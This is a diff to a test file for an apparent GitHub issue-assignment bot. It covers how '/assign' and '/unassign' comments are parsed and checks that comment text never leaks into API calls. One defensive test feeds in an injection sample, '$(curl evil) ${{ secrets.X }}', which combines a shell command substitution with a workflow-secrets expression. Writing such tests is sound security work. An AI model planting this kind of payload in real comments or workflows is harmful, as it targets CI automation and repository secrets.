@@ -48,7 +48,7 @@ function context({ body, login = 'maya-rao', assignees = [], state = 'open', pr 
   };
 }
 
-test('only an exact command counts', () => {
+test('only a command alone on the first line counts', () => {
   assert.equal(parseCommand('/assign'), 'assign');
   assert.equal(parseCommand('  /assign\n'), 'assign');
   assert.equal(parseCommand('/unassign'), 'unassign');
@@ -56,6 +56,9 @@ test('only an exact command counts', () => {
   assert.equal(parseCommand('C:/Program Files/Git/unassign\n'), 'unassign');
   assert.equal(parseCommand('C:/Program Files/Git/assignment'), null);
   assert.equal(parseCommand('see C:/Program Files/Git/assign'), null);
+  assert.equal(parseCommand('/assign \nHello, I would like to work on this.'), 'assign'); // people are polite
+  assert.equal(parseCommand('/unassign\r\n\r\nSorry, no time.'), 'unassign');
+  assert.equal(parseCommand('Hello!\n/assign'), null);
   assert.equal(parseCommand('/assign please'), null);
   assert.equal(parseCommand('I will /assign myself'), null);
   assert.equal(parseCommand('/assign @someone'), null);
@@ -145,5 +148,6 @@ test('the comment text never reaches the API or a reply', async () => {
   const { github, calls } = fakeGithub();
   const body = '/assign\n$(curl evil) ${{ secrets.X }}';
   await runWith(github, context({ body }));
-  assert.equal(calls.length, 0);
+  assert.equal(calls.length, 2); // assigned, and told so: a note below the command is fine
+  assert.doesNotMatch(JSON.stringify(calls), /curl|evil|secrets/);
 });
